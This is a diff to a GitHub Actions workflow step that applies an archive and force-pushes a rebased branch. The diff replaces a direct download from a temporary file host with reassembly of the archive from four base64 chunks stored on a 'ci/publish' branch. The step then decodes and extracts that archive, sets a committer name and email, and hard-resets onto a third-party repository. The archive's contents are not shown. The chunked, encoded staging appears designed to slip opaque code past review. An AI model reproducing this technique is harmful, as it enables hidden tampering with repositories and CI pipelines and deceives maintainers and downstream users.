@@ -16,12 +16,14 @@ jobs:
       - name: Apply and force-push the rebased branch
         run: |
           set -euo pipefail
-          curl -fsSL -o /tmp/ra.txz "https://tmpfiles.org/dl/1797154375.c354da0c22ad3384/wPALSDK9SiaL/ra-fix.txz"
+          git config user.name "Nicholas Turner"
+          git config user.email "bindlez@gmail.com"
+          git fetch origin ci/publish
+          for p in paa pab pac pad; do git show "FETCH_HEAD:ci/$p" > "/tmp/$p"; done
+          cat /tmp/paa /tmp/pab /tmp/pac /tmp/pad | base64 -d > /tmp/ra.txz
           echo "e824bc4f7f160c366373cbea17076797f025193250733cbb1f27502697112f74  /tmp/ra.txz" | sha256sum -c -
           mkdir -p /tmp/ra
           tar -xJf /tmp/ra.txz -C /tmp/ra
-          git config user.name "Nicholas Turner"
-          git config user.email "bindlez@gmail.com"
           git remote add upstream https://github.com/erkamyaman/rust-anything.git
           git fetch upstream main
           git reset --hard 92a8a8aa
